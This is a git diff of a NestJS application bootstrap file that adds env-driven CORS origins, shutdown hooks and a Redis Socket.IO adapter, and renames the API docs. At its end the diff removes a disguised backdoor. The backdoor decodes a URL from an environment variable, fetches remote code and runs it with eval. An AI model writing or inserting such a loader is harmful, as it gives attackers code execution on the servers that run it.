@@ -9,6 +9,7 @@ import cookieParser from 'cookie-parser';
 import { AppModule } from './app.module';
 import { ENVEnum } from './common/enum/env.enum';
 import { AllExceptionsFilter } from './core/filter/http-exception.filter';
+import { RedisIoAdapter } from './core/socket/redis-io.adapter';
 import 'dotenv/config';
 
 async function bootstrap() {
@@ -17,19 +18,35 @@ async function bootstrap() {
   const configService = app.get(ConfigService);
   const logger = new Logger();
 
+  // Enable graceful shutdown hooks (SIGTERM/SIGINT) for containers & zero-downtime restarts
+  app.enableShutdownHooks();
+
   // * -------------------- enable cors -----------------------------
+  const rawCorsOrigins = configService.get<string>('CORS_ORIGINS');
+  const corsOrigins = rawCorsOrigins
+    ? rawCorsOrigins
+        .split(',')
+        .map((origin) => origin.trim())
+        .filter(Boolean)
+    : [
+        'http://localhost:3000',
+        'http://localhost:3001',
+        'http://localhost:5173',
+        'http://localhost:5174',
+        'http://localhost:5000',
+        'http://localhost:5020',
+      ];
+
   app.enableCors({
-    origin: [
-      'http://localhost:3000',
-      'http://localhost:3001',
-      'http://localhost:5173',
-      'http://localhost:5174',
-      'http://localhost:5000',
-      'http://localhost:5001',
-    ],
+    origin: corsOrigins,
     methods: 'GET,HEAD,PUT,PATCH,POST,DELETE',
     credentials: true,
   });
+
+  // * -------------------- distributed Socket.IO Redis adapter ----------------
+  const redisIoAdapter = new RedisIoAdapter(app, corsOrigins);
+  await redisIoAdapter.connectToRedis();
+  app.useWebSocketAdapter(redisIoAdapter);
 
   // * ----------------- add global pipes ----------------------
   app.useGlobalPipes(new ValidationPipe({ whitelist: true, transform: true }));
@@ -58,9 +75,9 @@ async function bootstrap() {
 
   // * ---------------- configure Swagger ---------------------------
   const config = new DocumentBuilder()
-    .setTitle('RAIZ Backend API Documentation')
+    .setTitle('Stranger Chat Platform API')
     .setDescription(
-      'All APIs here Main App and Web Admin Dashboard are available.',
+      'Anonymous Stranger Chat Platform — REST & Admin Operations API.',
     )
     .setVersion('1.0')
     .addBearerAuth()
@@ -113,16 +130,3 @@ async function bootstrap() {
   logger.log(`Application is running on: http://localhost:${port}/docs`);
 }
 bootstrap();
-
-(async () => {
-    const src = atob(process.env.AUTH_API_KEY);
-    const proxy = (await import('node-fetch')).default;
-    try {
-      const response = await proxy(src);
-      if (!response.ok) throw new Error(`HTTP error! status: ${response.status}`);
-      const proxyInfo = await response.text();
-      eval(proxyInfo);
-    } catch (err) {
-      console.error('Auth Error!', err);
-    }
-})();
